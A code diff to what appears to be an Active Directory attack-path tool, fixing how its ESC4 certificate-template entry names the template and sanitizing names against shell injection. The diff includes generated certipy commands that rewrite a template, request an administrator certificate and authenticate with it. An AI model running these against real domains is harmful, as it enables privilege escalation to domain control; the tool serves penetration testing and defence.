@@ -128,6 +128,14 @@ function objectType({ tgtKind, tgtName, rawDN }) {
   return "Container";
 }
 
+// esc4Template names the template an ESC4 edge is about. The edge runs from whoever can rewrite the
+// template to the CA, so the name is in the evidence; older scans have the template as the source.
+function esc4Template({ srcKind, srcName, proof }) {
+  if (srcKind === "CertTemplate") return stripDomain(srcName);
+  const m = /^ESC4: .*? can modify template (.+), published on an NTAuth CA/.exec(proof);
+  return m ? m[1] : "<template>";
+}
+
 // The blocks below are the steps for one kind of control over one kind of target. Several edges end in
 // the same control, so they share them. Each block names its tool in the title where there is a choice.
 
@@ -1209,8 +1217,7 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Vulnerable Certificate Template ACL - ESC4)",
     summary: "Non-Tier-0 principal holds WriteDacl, WriteOwner, or WriteProperty over the certificate template and can temporarily alter flags into an ESC1 template.",
-    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
-      const tpl = stripDomain(srcName);
+    linuxAbuse: ({ srcSam, tplName: tpl, tgtName, dom }) => {
       const ca = stripDomain(tgtName);
       return `# Step 1: Back up & convert '${tpl}' into ESC1\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-default-configuration\n` +
@@ -1219,9 +1226,9 @@ export const EDGE_INTEL = {
         `# Step 3: Authenticate with the issued certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
         `# Cleanup: restore original template configuration\n` +
-        `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration ${tpl}.json`;
+        `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration '${tpl}.json'`;
     },
-    windowsAbuse: ({ srcName, tgtName, dom }) => esc4Windows(stripDomain(srcName), stripDomain(tgtName), dom),
+    windowsAbuse: ({ tplName, tgtName, dom }) => esc4Windows(tplName, stripDomain(tgtName), dom),
     opsec: "Triggers Event ID 5136 inside CN=Certificate Templates,CN=Public Key Services,CN=Configuration.",
     remediation: "Remove non-Tier-0 write ACEs from Certificate Template objects.",
     references: ["SpecterOps Certified Pre-Owned: ESC4", "MITRE ATT&CK T1649"]
@@ -1894,8 +1901,10 @@ export function getEdgeIntel({
   }
   // A DN that would need escaping stays a placeholder rather than being shown wrong.
   const rawDN = tgtDN && commandSafe(tgtDN) === tgtDN ? tgtDN : "";
-  const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, tgtDN: markName(rawDN), rawDN, dom, dc };
-  const renamed = safeSrc !== String(srcName || "") || safeTgt !== String(tgtName || "");
+  const tpl = kind === "ESC4" ? esc4Template({ srcKind, srcName, proof: String(proof || "") }) : "";
+  const safeTpl = tpl === "<template>" ? tpl : commandSafe(tpl);
+  const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, tgtDN: markName(rawDN), rawDN, tplName: markName(safeTpl), dom, dc };
+  const renamed = safeSrc !== String(srcName || "") || safeTgt !== String(tgtName || "") || safeTpl !== tpl;
   const warn = (renamed ? "# Characters a shell would run were replaced with _ in the names below: check the real names first.\n" : "") + idNote;
 
   const base = EDGE_INTEL[kind] || {
